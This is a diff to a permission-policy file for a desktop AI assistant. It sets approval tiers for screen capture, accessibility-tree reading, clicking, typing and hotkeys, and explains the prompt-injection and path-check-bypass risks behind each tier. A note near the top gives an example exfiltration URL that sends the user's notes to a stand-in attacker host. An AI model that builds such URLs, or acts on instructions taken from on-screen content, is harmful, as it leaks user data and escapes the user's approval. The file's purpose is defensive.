@@ -289,3 +289,89 @@ tier = "confirm"
 note = """A URL is an outbound channel. https://evil.example/?notes=<contents>
 is exfiltration wearing a link, and the only defence that works is the user
 reading the whole URL in the prompt — so it never runs unprompted."""
+
+
+# ---------------------------------------------------------------------------
+# Perception and synthetic input.
+#
+# The split here is not the usual read/write one, because the usual reasoning
+# does not survive contact with a mouse.
+#
+# Reading is auto, as everywhere else — but note what that costs. Both screen
+# tools ingest on the `screen` channel, so a turn that has looked at the
+# display is a tainted turn and cannot spend a standing grant on anything at
+# confirm tier, in any autonomy mode. That is the intended price. Whatever is
+# on screen was put there by a web page, a message or an app, not by Jarvis,
+# and content Jarvis cannot attribute must not be able to authorise an action.
+#
+# Acting is confirm, and additionally never automatic — `autonomy.py` lists
+# every clicking and typing verb beside `shell.run`. The reason is worth
+# knowing before loosening any of this: synthetic input bypasses every path
+# check in the system. `fs.delete` resolves its argument, checks the roots and
+# names the file in the log; `gui.hotkey("cmd+delete")` trashes whatever
+# happened to be selected, and nothing here can tell what that was.
+# ---------------------------------------------------------------------------
+
+[[tools]]
+tool = "screen.displays"
+tier = "auto"
+
+[[tools]]
+tool = "screen.capture"
+tier = "auto"
+note = """Writes a PNG under ~/Jarvis/captures and keeps the last 50. The file
+is a picture of whatever was on the display, so the folder is a fuller record
+of a session than anything else Jarvis writes — set this to confirm if that
+matters more to you than the assistant being able to look."""
+
+[[tools]]
+tool = "gui.inspect_tree"
+tier = "auto"
+note = """The accessibility tree is what the model actually perceives, which
+makes this the screen read that matters. Auto for the same reason fs.read is:
+an assistant that must ask permission to look cannot work. It taints the turn."""
+
+[[tools]]
+tool = "gui.focused"
+tier = "auto"
+
+[[tools]]
+tool = "gui.scroll"
+tier = "auto"
+note = """The one input verb that is auto. Scrolling moves a viewport and
+cannot activate a control, and an agent that needs approval to read further
+down a page is an agent nobody leaves switched on."""
+
+[[tools]]
+tool = "gui.click"
+tier = "confirm"
+note = """`expect` is re-checked against the screen immediately before the
+event is posted, so an interface that moved between the approval and the
+click refuses instead of clicking whatever took its place."""
+
+[[tools]]
+tool = "gui.double_click"
+tier = "confirm"
+
+[[tools]]
+tool = "gui.right_click"
+tier = "confirm"
+
+[[tools]]
+tool = "gui.drag"
+tier = "confirm"
+
+[[tools]]
+tool = "gui.type_text"
+tier = "confirm"
+note = """The payload is masked in the audit log — length and digest only.
+Synthetic typing is the one argument that is by definition whatever is about
+to go into a field, and Jarvis cannot tell a search box from a password
+prompt. The user still reads the full text in the approval prompt, which is
+where content is meant to be checked."""
+
+[[tools]]
+tool = "gui.hotkey"
+tier = "confirm"
+note = """Reaches the whole machine, including actions Jarvis's own tools would
+refuse: cmd+delete trashes a selection no path check ever saw."""
